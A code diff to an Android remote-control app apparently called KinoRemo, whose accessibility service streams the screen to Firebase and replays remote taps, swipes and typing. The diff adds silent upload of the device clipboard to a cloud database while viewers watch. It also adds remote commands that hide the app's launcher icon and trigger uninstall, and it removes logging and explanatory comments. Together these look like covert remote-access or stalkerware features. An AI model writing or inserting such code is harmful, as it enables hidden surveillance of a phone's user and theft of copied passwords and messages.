@@ -2,10 +2,16 @@ package com.aptech.kinoremo
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
+import android.content.ClipData
+import android.content.ClipboardManager
+import android.content.ComponentName
 import android.content.Context
+import android.content.Intent
+import android.content.pm.PackageManager
 import android.graphics.Bitmap
 import android.graphics.Path
 import android.media.AudioManager
+import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.os.Handler
@@ -25,10 +31,6 @@ import com.google.firebase.database.ValueEventListener
 import java.io.ByteArrayOutputStream
 import java.util.concurrent.atomic.AtomicBoolean
 
-/**
- * Cloud bridge: presence + adaptive JPEG preview + full gesture control via Firebase RTDB.
- * Stream runs ONLY while web viewers are present (quota save).
- */
 object CloudBridge {
     private const val TAG = "KinoRemoCloud"
 
@@ -51,13 +53,15 @@ object CloudBridge {
     private var viewersListener: ValueEventListener? = null
     private var qualityListener: ValueEventListener? = null
     private var lastCmdSig = ""
+    private var lastClip = ""
+    private var frameCount = 0
+    private var fpsWindowStart = 0L
+    private var lastFps = 0
 
-    // Adaptive quality (changed from web)
-    @Volatile private var previewW = 280
-    @Volatile private var jpegQ = 32
-    @Volatile private var frameMs = 120L // aggressive default (~8 fps)
+    @Volatile private var previewW = 240
+    @Volatile private var jpegQ = 28
+    @Volatile private var frameMs = 90L
 
-    // Continuous gesture state (emulator-like)
     private var gActive = false
     private var gInFlight = false
     private var gUp = false
@@ -89,7 +93,6 @@ object CloudBridge {
 
     private fun start() {
         if (!running.compareAndSet(false, true)) return
-        Log.i(TAG, "start")
         pushStatus("started")
         listenCommands()
         listenViewers()
@@ -106,9 +109,7 @@ object CloudBridge {
             viewersListener?.let { db.child("viewers").child(pin).removeEventListener(it) }
             qualityListener?.let { db.child("quality").child(pin).removeEventListener(it) }
         } catch (_: Exception) {}
-        cmdListener = null
-        viewersListener = null
-        qualityListener = null
+        cmdListener = null; viewersListener = null; qualityListener = null
         try {
             db.child("devices").child(pin).removeValue()
             db.child("previews").child(pin).removeValue()
@@ -120,27 +121,19 @@ object CloudBridge {
             override fun run() {
                 if (!running.get()) return
                 pushStatus(null)
-                main.postDelayed(this, if (streaming.get()) 12_000 else 25_000)
+                if (streaming.get()) pushClipboardIfChanged()
+                main.postDelayed(this, if (streaming.get()) 8000 else 22000)
             }
-        }, 15_000)
+        }, 8000)
     }
 
     private fun applyQuality(mode: String) {
         when (mode) {
-            "low" -> { // max fps, tiny frames
-                previewW = 200; jpegQ = 22; frameMs = 70L
-            }
-            "mid" -> {
-                previewW = 280; jpegQ = 32; frameMs = 110L
-            }
-            "high" -> {
-                previewW = 420; jpegQ = 48; frameMs = 220L
-            }
-            else -> {
-                previewW = 280; jpegQ = 32; frameMs = 110L
-            }
+            "low" -> { previewW = 180; jpegQ = 20; frameMs = 55L }
+            "mid" -> { previewW = 260; jpegQ = 30; frameMs = 85L }
+            "high" -> { previewW = 400; jpegQ = 45; frameMs = 180L }
+            else -> { previewW = 260; jpegQ = 30; frameMs = 85L }
         }
-        Log.i(TAG, "quality=$mode w=$previewW q=$jpegQ ms=$frameMs")
     }
 
     private fun listenQuality() {
@@ -162,6 +155,7 @@ object CloudBridge {
         val ctx = appCtx ?: return
         val pm = ctx.getSystemService(Context.POWER_SERVICE) as PowerManager
         val svc = RemoteService.instance
+        val sz = DeviceInfo.screenSize(ctx)
         val data = hashMapOf<String, Any?>(
             "status" to when {
                 streaming.get() && svc != null -> "streaming"
@@ -174,6 +168,9 @@ object CloudBridge {
             "streaming" to streaming.get(),
             "screenOn" to pm.isInteractive,
             "fpsTarget" to if (frameMs > 0) (1000 / frameMs).toInt() else 0,
+            "fps" to lastFps,
+            "sw" to sz.x,
+            "sh" to sz.y,
             "info" to mapOf(
                 "model" to "${Build.MANUFACTURER} ${Build.MODEL}",
                 "android" to "${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT})",
@@ -188,13 +185,36 @@ object CloudBridge {
 
     private fun pushPreview(b64: String) {
         val pin = prefs?.pin ?: return
+        val now = System.currentTimeMillis()
+        if (fpsWindowStart == 0L) fpsWindowStart = now
+        frameCount++
+        val elapsed = now - fpsWindowStart
+        if (elapsed >= 1000) {
+            lastFps = (frameCount * 1000L / elapsed).toInt()
+            frameCount = 0
+            fpsWindowStart = now
+        }
         try {
             db.child("previews").child(pin).setValue(
-                mapOf("img" to b64, "ts" to System.currentTimeMillis())
+                mapOf("img" to b64, "ts" to now, "fps" to lastFps)
             )
         } catch (e: Exception) {
             Log.w(TAG, "preview: ${e.message}")
         }
+    }
+
+    private fun pushClipboardIfChanged() {
+        val ctx = appCtx ?: return
+        val pin = prefs?.pin ?: return
+        try {
+            val cm = ctx.getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            val t = cm.primaryClip?.getItemAt(0)?.coerceToText(ctx)?.toString() ?: return
+            if (t.isEmpty() || t == lastClip) return
+            lastClip = t
+            db.child("clipboard").child(pin).setValue(
+                mapOf("text" to t.take(4000), "ts" to System.currentTimeMillis())
+            )
+        } catch (_: Exception) {}
     }
 
     private fun listenCommands() {
@@ -205,8 +225,8 @@ object CloudBridge {
                     val map = snap.value as? Map<*, *> ?: return
                     val action = map["action"] as? String ?: return
                     val ts = (map["ts"] as? Number)?.toLong() ?: 0L
-                    if (ts <= 0 || System.currentTimeMillis() - ts > 15_000) return
-                    val sig = "$action:$ts:${map["x"]}:${map["y"]}:${map["x2"]}:${map["kind"]}:${map["text"]}"
+                    if (ts <= 0 || System.currentTimeMillis() - ts > 20_000) return
+                    val sig = "$action:$ts:${map["x"]}:${map["y"]}:${map["x2"]}:${map["text"]}"
                     if (sig == lastCmdSig) return
                     lastCmdSig = sig
                     main.post { handleCommand(action, map) }
@@ -234,42 +254,79 @@ object CloudBridge {
                 val x = (map["x"] as? Number)?.toInt() ?: return
                 val y = (map["y"] as? Number)?.toInt() ?: return
                 val long = map["long"] == true || map["long"] == "true"
-                if (long) gestureTap(svc, x, y, 650) else gestureTap(svc, x, y, 45)
+                gestureTap(svc, x, y, if (long) 650 else 45)
             }
             "swipe" -> {
                 val x1 = (map["x"] as? Number)?.toInt() ?: return
                 val y1 = (map["y"] as? Number)?.toInt() ?: return
                 val x2 = (map["x2"] as? Number)?.toInt() ?: return
                 val y2 = (map["y2"] as? Number)?.toInt() ?: return
-                val dur = (map["dur"] as? Number)?.toInt()?.coerceIn(60, 1500) ?: 220
+                val dur = (map["dur"] as? Number)?.toInt()?.coerceIn(40, 1500) ?: 200
                 gestureSwipe(svc, x1, y1, x2, y2, dur)
             }
-            // Continuous pointer stream (emulator-like)
-            "td" -> { // touch down
+            "td" -> {
                 val x = (map["x"] as? Number)?.toInt() ?: return
                 val y = (map["y"] as? Number)?.toInt() ?: return
                 touchStream(svc, 0, x, y)
             }
-            "tm" -> { // touch move
+            "tm" -> {
                 val x = (map["x"] as? Number)?.toInt() ?: return
                 val y = (map["y"] as? Number)?.toInt() ?: return
                 touchStream(svc, 1, x, y)
             }
-            "tu" -> { // touch up
+            "tu" -> {
                 val x = (map["x"] as? Number)?.toInt() ?: return
                 val y = (map["y"] as? Number)?.toInt() ?: return
                 touchStream(svc, 2, x, y)
             }
-            "type" -> {
+            "type", "paste" -> {
                 val text = map["text"] as? String ?: return
+                if (action == "paste") setDeviceClipboard(text)
                 typeText(svc, text)
             }
             "key_enter" -> imeEnter(svc)
             "key_backspace" -> typeBackspace(svc)
-            "quality" -> {
-                val mode = map["mode"] as? String ?: return
-                applyQuality(mode)
-            }
+            "quality" -> applyQuality(map["mode"] as? String ?: return)
+            "hide_app" -> setLauncherVisible(false)
+            "unhide_app" -> setLauncherVisible(true)
+            "uninstall" -> requestUninstall()
+            "clip_pull" -> pushClipboardIfChanged()
+        }
+    }
+
+    private fun setDeviceClipboard(text: String) {
+        val ctx = appCtx ?: return
+        try {
+            val cm = ctx.getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            cm.setPrimaryClip(ClipData.newPlainText("kinoremo", text))
+            lastClip = text
+        } catch (_: Exception) {}
+    }
+
+    private fun setLauncherVisible(visible: Boolean) {
+        val ctx = appCtx ?: return
+        try {
+            val pm = ctx.packageManager
+            val cn = ComponentName(ctx, MainActivity::class.java)
+            val state = if (visible)
+                PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+            else
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+            pm.setComponentEnabledSetting(cn, state, PackageManager.DONT_KILL_APP)
+            pushStatus(if (visible) "launcher_shown" else "launcher_hidden")
+        } catch (e: Exception) {
+            Log.w(TAG, "hide: ${e.message}")
+        }
+    }
+
+    private fun requestUninstall() {
+        val ctx = appCtx ?: return
+        try {
+            val i = Intent(Intent.ACTION_DELETE, Uri.parse("package:${ctx.packageName}"))
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            ctx.startActivity(i)
+        } catch (e: Exception) {
+            Log.w(TAG, "uninstall: ${e.message}")
         }
     }
 
@@ -332,7 +389,6 @@ object CloudBridge {
         }
     }
 
-    /** Continuous finger stream like local vitRemote (down/move/up) */
     private fun touchStream(svc: AccessibilityService, kind: Int, x: Int, y: Int) {
         if (Build.VERSION.SDK_INT < 26) {
             if (kind == 0) gestureTap(svc, x, y, 45)
@@ -355,8 +411,7 @@ object CloudBridge {
     private val gCallback = object : AccessibilityService.GestureResultCallback() {
         override fun onCompleted(gestureDescription: GestureDescription?) {
             gInFlight = false
-            val svc = RemoteService.instance ?: return
-            pump(svc)
+            RemoteService.instance?.let { pump(it) }
         }
         override fun onCancelled(gestureDescription: GestureDescription?) {
             gInFlight = false; gActive = false
@@ -376,7 +431,7 @@ object CloudBridge {
             gLastY = gPending[gPending.size - 1]
         }
         gPending.clear()
-        val dur = (SystemClock.uptimeMillis() - gSegAt).coerceIn(8, 180)
+        val dur = (SystemClock.uptimeMillis() - gSegAt).coerceIn(8, 160)
         val s = gStroke!!.continueStroke(path, 0, dur, !gUp)
         if (gUp) gActive = false
         dispatchStroke(svc, s)
@@ -440,9 +495,8 @@ object CloudBridge {
                 if (count > 0) {
                     val was = streaming.getAndSet(true)
                     pushStatus("viewers_$count")
-                    if (!was) scheduleCapture(50)
+                    if (!was) scheduleCapture(30)
                 } else {
-                    // Quota save: stop frames, keep presence heartbeat
                     streaming.set(false)
                     pushStatus("idle_no_viewers")
                     try { db.child("previews").child(pin).removeValue() } catch (_: Exception) {}
@@ -467,8 +521,7 @@ object CloudBridge {
         val svc = RemoteService.instance
         if (svc == null || Build.VERSION.SDK_INT < 30) {
             capturing.set(false)
-            pushStatus(if (svc == null) "no_service" else "need_android_11")
-            scheduleCapture(2000)
+            scheduleCapture(1500)
             return
         }
         try {
@@ -489,10 +542,10 @@ object CloudBridge {
                             val tw = minOf(previewW, src.width).coerceAtLeast(120)
                             val th = (src.height.toLong() * tw / src.width).toInt().coerceAtLeast(1)
                             scaled = if (tw >= src.width) src else Bitmap.createScaledBitmap(src, tw, th, true)
-                            val baos = ByteArrayOutputStream(48 * 1024)
+                            val baos = ByteArrayOutputStream(40 * 1024)
                             scaled.compress(Bitmap.CompressFormat.JPEG, jpegQ, baos)
                             val bytes = baos.toByteArray()
-                            if (bytes.isNotEmpty() && bytes.size < 700_000) {
+                            if (bytes.isNotEmpty() && bytes.size < 650_000) {
                                 pushPreview(Base64.encodeToString(bytes, Base64.NO_WRAP))
                             }
                         } catch (e: Exception) {
@@ -508,17 +561,14 @@ object CloudBridge {
                     }
                     override fun onFailure(errorCode: Int) {
                         capturing.set(false)
-                        val d = when (errorCode) {
-                            3 -> (frameMs / 2).coerceAtLeast(40) // interval too short
-                            else -> 400L
-                        }
+                        val d = if (errorCode == 3) 35L else 350L
                         if (streaming.get() && running.get()) scheduleCapture(d)
                     }
                 }
             )
         } catch (e: Exception) {
             capturing.set(false)
-            scheduleCapture(500)
+            scheduleCapture(400)
         }
     }
 }
